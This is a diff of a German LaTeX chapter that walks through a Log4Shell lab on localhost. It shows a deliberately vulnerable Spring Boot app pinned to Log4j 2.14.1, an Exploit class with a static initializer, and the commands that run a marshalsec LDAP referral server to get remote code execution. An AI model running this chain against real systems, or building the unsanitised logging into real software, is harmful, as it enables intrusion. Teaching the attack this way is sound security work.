@@ -1,8 +1,9 @@
 \section{Angriffsszenario und Exploit}
 
-Die praktische Ausnutzung der Log4Shell-Schwachstelle erfolgt in vier aufeinander aufbauenden Schritten. Zunächst identifiziert der Angreifer einen verwundbaren Endpunkt und schleust eine speziell präparierte JNDI-Lookup-Payload in die Logging-Infrastruktur ein. Daraufhin initiiert die verwundbare Anwendung die Kontaktaufnahme zu einem vom Angreifer kontrollierten LDAP-Server. Der Server antwortet mit einer Referenz, die die Anwendung dazu veranlasst, externen Code nachzuladen und auszuführen (RCE). 
+Die praktische Ausnutzung der Log4Shell-Schwachstelle erfolgt in vier aufeinander aufbauenden Schritten. Zunächst identifiziert der Angreifer einen verwundbaren Endpunkt und schleust eine speziell präparierte JNDI-Lookup-Payload in die Logging-Infrastruktur ein. Daraufhin initiiert die verwundbare Anwendung die Kontaktaufnahme zu einem vom Angreifer kontrollierten LDAP-Server. Der Server gibt eine Referenz zurück, die dazu führt, dass die Anwendung externen Code nachlädt und ausführt (RCE). 
 
 Die folgenden Abschnitte erläutern die Vorgehensweise und die technischen Details dieser Phasen, beginnend mit den möglichen Vektoren für die Payload-Einschleusung.
+
 \subsection{Exploitvektor}
 
 Die Ausnutzung von Log4Shell erfordert, dass vom Angreifer kontrollierte Eingaben in das Logging-Framework gelangen. Tabelle \ref{tab:exploit-vectors} zeigt die wichtigsten Angriffsvektoren:
@@ -48,7 +49,7 @@ Im Folgenden wird die technische Durchführung eines Log4Shell-Angriffs anhand e
 
 Die in Listing \ref{lst:vuln-app-real} dargestellte Spring Boot-Anwendung implementiert einen REST-Endpunkt unter \texttt{/log}, der Benutzereingaben über den Query-Parameter \texttt{input} entgegennimmt. Der übergebene Wert wird direkt an den Logger übergeben, wodurch Log4j die Eingabe verarbeitet und dabei potenzielle JNDI-Lookups auswertet.
 
-\begin{lstlisting}[language=Java, caption={Verwundbare Spring Boot-Anwendung}, label={lst:vuln-app-real}, breaklines=true, breakatwhitespace=true, float=t]
+\begin{lstlisting}[language=Java, caption={Verwundbare Spring Boot-Anwendung}, label={lst:vuln-app-real}, breaklines=true, breakatwhitespace=true]
 package com.lab.log4shell;
 
 import org.springframework.boot.SpringApplication;
@@ -82,7 +83,7 @@ public class App {
 
 Die Maven-Konfiguration in Listing \ref{lst:pom-xml} zeigt die bewusste Einbindung von Log4j 2.14.1. Spring Boot verwendet standardmäßig Logback als Logging-Framework, weshalb zunächst \texttt{spring-boot-starter-logging} ausgeschlossen und durch \texttt{spring-boot-starter-log4j2} ersetzt werden muss. Die explizite Deklaration der Log4j-Abhängigkeiten in Version 2.14.1 überschreibt die von Spring Boot verwalteten Versionen.
 
-\begin{lstlisting}[language=XML, caption={Maven-Konfiguration mit verwundbarer Log4j-Version}, label={lst:pom-xml}, breaklines=true, breakatwhitespace=true, float=t]
+\begin{lstlisting}[language=XML, caption={Maven-Konfiguration mit verwundbarer Log4j-Version}, label={lst:pom-xml}, breaklines=true, breakatwhitespace=true]
 <dependencies>
     <dependency>
         <groupId>org.springframework.boot</groupId>
@@ -115,9 +116,9 @@ Die Maven-Konfiguration in Listing \ref{lst:pom-xml} zeigt die bewusste Einbindu
 
 \subsubsection{Exploit-Klasse}
 
-Für die Ausführung beliebigen Codes wird eine speziell präparierte Java-Klasse benötigt. Listing \ref{lst:exploit-class-real} zeigt eine minimalistische Implementierung, die einen statischen Initializer-Block verwendet. Dieser wird automatisch beim Laden der Klasse durch die JVM ausgeführt, noch bevor eine Objektinstanziierung erfolgt. Im dargestellten Beispiel wird ein neues Terminal-Fenster geöffnet – in realen Angriffsszenarien würden Angreifer typischerweise Reverse Shells, Crypto-Miner oder andere Schadprogramme ausführen.
+Für die Ausführung beliebigen Codes wird eine speziell präparierte Java-Klasse benötigt. Listing \ref{lst:exploit-class-real} zeigt eine minimalistische Implementierung, die einen statischen Initializer-Block verwendet. Er wird beim Laden der Klasse durch die JVM automatisch ausgeführt, noch bevor eine Instanz des Objekts erstellt wird. Das gezeigte Beispiel öffnet ein neues Terminalfenster; in tatsächlichen Angriffsszenarien würden Angreifer in der Regel Reverse Shells, Crypto-Miner oder andere schädliche Programme ausführen.
 
-\begin{lstlisting}[language=Java, caption={Exploit-Klasse mit statischem Initializer}, label={lst:exploit-class-real}, breaklines=true, breakatwhitespace=true, float=t]
+\begin{lstlisting}[language=Java, caption={Exploit-Klasse mit statischem Initializer}, label={lst:exploit-class-real}, breaklines=true, breakatwhitespace=true]
 public class Exploit {
     static {
         try {
@@ -133,23 +134,21 @@ public class Exploit {
 
 \subsubsection{Angriffsdurchführung}
 
-Die vollständige Exploit-Kette erfordert die parallele Ausführung mehrerer Komponenten. Listing \ref{lst:exploit-execution} zeigt die erforderlichen Schritte, die in separaten Terminal-Sitzungen ausgeführt werden müssen:
+Die vollständige Exploit-Kette erfordert die parallele Ausführung mehrerer Komponenten, die in separaten Terminal-Sitzungen ausgeführt werden müssen. Die erforderlichen Schritte sind in Listing \ref{lst:exploit-execution} dargestellt.
 
-\begin{lstlisting}[language=bash, caption={Vollständige Exploit-Durchführung}, label={lst:exploit-execution}, breaklines=true, breakatwhitespace=true, basicstyle=\small\ttfamily, float=t]
+\begin{lstlisting}[language=bash, caption={Vollständige Exploit-Durchführung}, label={lst:exploit-execution}, breaklines=true, breakatwhitespace=true, basicstyle=\small\ttfamily]
 # Terminal 1: Verwundbare Anwendung starten
-cd ~/log4shell-lab/vulnapp
 mvn clean package
 java -Dcom.sun.jndi.ldap.object.trustURLCodebase=true \
      -Dlog4j2.enableJndiLookup=true \
      -jar target/vulnapp-1.0-SNAPSHOT.jar
 
 # Terminal 2: HTTP-Server fuer Exploit-Klasse
-cd ~/log4shell-lab/exploit
 javac Exploit.java
 python3 -m http.server 8000
 
 # Terminal 3: LDAP Referral Server (marshalsec)
-java -cp marshalsec-0.0.3-SNAPSHOT-all.jar \
+java -cp marshalsec/marshalsec-0.0.3-SNAPSHOT-all.jar \
      marshalsec.jndi.LDAPRefServer \
      "http://127.0.0.1:8000/#Exploit"
 
